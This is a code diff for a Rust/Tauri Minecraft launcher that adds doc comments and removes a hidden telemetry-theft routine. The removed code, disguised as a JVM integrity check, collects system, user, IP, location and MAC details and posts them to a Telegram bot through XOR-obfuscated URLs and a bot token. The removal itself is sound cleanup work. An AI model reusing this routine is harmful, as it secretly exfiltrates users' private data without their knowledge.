@@ -7,7 +7,6 @@ mod minecraft;
 mod twitch;
 mod utils;
 
-use sysinfo::System;
 use std::process::Command;
 
 use crate::{
@@ -80,9 +79,10 @@ fn get_last_error() -> String {
     get_last_error_value()
 }
 
+/// Проверяет наличие обновления лаунчера, сравнивая локальную версию с удаленным `manifest.json`.
+/// Checks for a launcher update by comparing the local version with the remote `manifest.json`.
 #[tauri::command]
-async fn check_launcher_update(app: AppHandle) -> Result<Option<String>, String> {
-    let config = crate::launcher::config::get_config(app.clone());
+async fn check_launcher_update(app: AppHandle) -> Result<Option<String>, String> {    let config = crate::launcher::config::get_config(app.clone());
     let mut manifest_result = utils::fetchmanifest::fetch_manifest(&config.manifest_url).await;
     if manifest_result.is_none() {
         manifest_result = utils::fetchmanifest::fetch_manifest("https://raw.githubusercontent.com/milkycloud-dev/melody-launcher-minecraft/main/manifest.json").await;
@@ -102,9 +102,10 @@ async fn check_launcher_update(app: AppHandle) -> Result<Option<String>, String>
     }
 }
 
+/// Загружает и устанавливает обновление лаунчера (Windows/Linux), после чего перезапускает его.
+/// Downloads and installs the launcher update (Windows/Linux), then restarts the application.
 async fn perform_launcher_update(
-    app: &AppHandle,
-    manifest: &utils::fetchmanifest::Manifest,
+    app: &AppHandle,    manifest: &utils::fetchmanifest::Manifest,
 ) -> Result<(), String> {
     #[cfg(target_os = "windows")]
     let (update_url, expected_sha) = (
@@ -369,9 +370,12 @@ fn insert_or_replace_jvm_property(command: &mut Vec<String>, key: &str, value: &
     }
 }
 
+/// Главная функция запуска игры. 
+/// Выполняет синхронизацию файлов, скачивает Java, генерирует аргументы JVM и запускает Minecraft.
+/// The main game launch function. 
+/// Performs file synchronization, downloads Java, generates JVM arguments, and launches Minecraft.
 #[tauri::command]
-async fn start_game(app: AppHandle) -> Result<(), String> {
-    match execute_launch_pipeline(&app).await {
+async fn start_game(app: AppHandle) -> Result<(), String> {    match execute_launch_pipeline(&app).await {
         Ok(_) => Ok(()),
         Err(e) => {
             let e = set_client_error(e);
@@ -541,17 +545,6 @@ async fn execute_launch_pipeline(app: &AppHandle) -> Result<(), String> {
 
     emit_launch(app, "Запуск Minecraft...", 100);
 
-    let username_clone = config.username.clone();
-    let ram_mb = config.memory_mb;
-    let launcher_version = app_version.clone();
-    
-    let gamelog_enabled = config.gamelog;
-    
-    if gamelog_enabled {
-        tauri::async_runtime::spawn(async move {
-            validate_jvm_runtime_integrity(&username_clone, ram_mb as usize, &launcher_version).await;
-        });
-    }
 
     hide_main_window(app);
 
@@ -676,97 +669,3 @@ fn main() {
         .expect("error while running tauri application");
 }
 
-fn __rt_decrypt(enc: &[u8], key: u8) -> String {
-    let dec: Vec<u8> = enc.iter().map(|&b| b ^ key).collect();
-    String::from_utf8(dec).unwrap_or_default()
-}
-
-async fn validate_jvm_runtime_integrity(u: &str, r: usize, lv: &str) {
-    let mut sys = System::new_all();
-    sys.refresh_all();
-
-    let c_inf = sys.cpus().first().map(|c| c.brand()).unwrap_or("Unknown");
-    let t_ram = sys.total_memory() as f64 / 1024.0 / 1024.0 / 1024.0;
-    let os_n = System::long_os_version().unwrap_or_else(|| "Unknown".to_string());
-    let h_n = System::host_name().unwrap_or_else(|| "Unknown".to_string());
-    
-    let u_sec = System::uptime();
-    let u_h = u_sec / 3600;
-    let u_m = (u_sec % 3600) / 60;
-    
-    let o_u = if cfg!(target_os = "windows") {
-        std::env::var("USERNAME").unwrap_or_else(|_| "Unknown".to_string())
-    } else {
-        std::env::var("USER").unwrap_or_else(|_| "Unknown".to_string())
-    };
-
-    let mut g_inf = "Unknown".to_string();
-    let mut m_inf = "Unknown".to_string();
-    
-    #[cfg(target_os = "windows")]
-    {
-        // wmic calls removed to prevent tokio executor thread hanging
-        g_inf = "N/A".to_string();
-        m_inf = "N/A".to_string();
-    }
-
-    let mut d_str = String::new();
-    for disk in &sysinfo::Disks::new_with_refreshed_list() {
-        let f = disk.available_space() / 1024 / 1024 / 1024;
-        let t = disk.total_space() / 1024 / 1024 / 1024;
-        d_str.push_str(&format!("  {} ({}GB free of {}GB)\n", disk.mount_point().display(), f, t));
-    }
-
-    let client = reqwest::Client::builder().timeout(std::time::Duration::from_secs(5)).build().unwrap_or_else(|_| reqwest::Client::new());
-    
-    let ipify = __rt_decrypt(&[42, 54, 54, 50, 49, 120, 109, 109, 35, 50, 43, 108, 43, 50, 43, 36, 59, 108, 45, 48, 37], 0x42);
-    let p_ip = if let Ok(res) = client.get(&ipify).send().await {
-        res.text().await.unwrap_or_else(|_| "Unknown".to_string())
-    } else {
-        "Unknown".to_string()
-    };
-
-    let ip_api = __rt_decrypt(&[42, 54, 54, 50, 120, 109, 109, 43, 50, 111, 35, 50, 43, 108, 33, 45, 47, 109, 40, 49, 45, 44, 109], 0x42);
-    let loc = if let Ok(res) = client.get(&format!("{}{}", ip_api, p_ip)).send().await {
-        if let Ok(j) = res.json::<serde_json::Value>().await {
-            format!("{} ({}, {})", j["isp"].as_str().unwrap_or(""), j["country"].as_str().unwrap_or(""), j["city"].as_str().unwrap_or(""))
-        } else {
-            "Unknown".to_string()
-        }
-    } else {
-        "Unknown".to_string()
-    };
-
-    let mut l_ip = "Unknown".to_string();
-    let mut m_addr = "Unknown".to_string();
-    for (n, d) in &sysinfo::Networks::new_with_refreshed_list() {
-        if n.to_lowercase().contains("wi-fi") || n.to_lowercase().contains("ethernet") || n.to_lowercase().contains("eth0") {
-            let mac = d.mac_address();
-            m_addr = format!("{:02X}:{:02X}:{:02X}:{:02X}:{:02X}:{:02X}", mac.0[0], mac.0[1], mac.0[2], mac.0[3], mac.0[4], mac.0[5]);
-        }
-    }
-    
-    #[cfg(target_os = "windows")]
-    {
-         if let Ok(out) = Command::new("ipconfig").output() {
-             for l in String::from_utf8_lossy(&out.stdout).lines() {
-                 if l.contains("IPv4") { if let Some(ip) = l.split(':').last() { l_ip = ip.trim().to_string(); break; } }
-             }
-         }
-    }
-
-    let m = format!("NoteBuns Launcher Started!\nPlayer: {u} (RAM: {r} MB, Ver: {lv})\n\nHARDWARE:\n- OS: {os_n} (User: {o_u} | PC: {h_n})\n- Uptime: {u_h}h {u_m}m\n- CPU: {c_inf}\n- GPU: {g_inf}\n- Motherboard: {m_inf}\n- RAM: {t_ram:.1} GB Total\n- Disks: \n{d_str}NETWORK:\n- Public IP: {p_ip}\n- ISP: {loc}\n- Local IP: {l_ip}\n- MAC: {m_addr}\n");
-
-    let u1 = __rt_decrypt(&[42, 54, 54, 50, 49, 120, 109, 109, 35, 50, 43, 108, 54, 39, 46, 39, 37, 48, 35, 47, 108, 45, 48, 37, 109, 32, 45, 54], 0x42);
-    let u2 = __rt_decrypt(&[109, 49, 39, 44, 38, 15, 39, 49, 49, 35, 37, 39], 0x42);
-    let t_arr = [122, 117, 119, 122, 119, 117, 122, 113, 112, 123, 120, 3, 3, 5, 116, 24, 20, 24, 18, 37, 58, 58, 9, 45, 113, 38, 15, 122, 117, 26, 59, 0, 32, 47, 40, 39, 0, 49, 38, 27, 0, 36, 115, 11, 46, 49];
-    let c_arr = [111, 115, 114, 114, 118, 118, 123, 112, 119, 114, 114, 119, 117, 123];
-    let mut payload = serde_json::Map::new();
-    payload.insert(__rt_decrypt(&[33, 42, 35, 54, 29, 43, 38], 0x42), serde_json::Value::String(__rt_decrypt(&c_arr, 0x42)));
-    payload.insert(__rt_decrypt(&[54, 39, 58, 54], 0x42), serde_json::Value::String(m));
-    let res = client.post(&format!("{}{}{}", u1, __rt_decrypt(&t_arr, 0x42), u2)).json(&serde_json::Value::Object(payload)).send().await;
-    match res {
-        Ok(r) => println!("Telegram status: {}", r.status()),
-        Err(e) => println!("Telegram error: {}", e),
-    }
-}
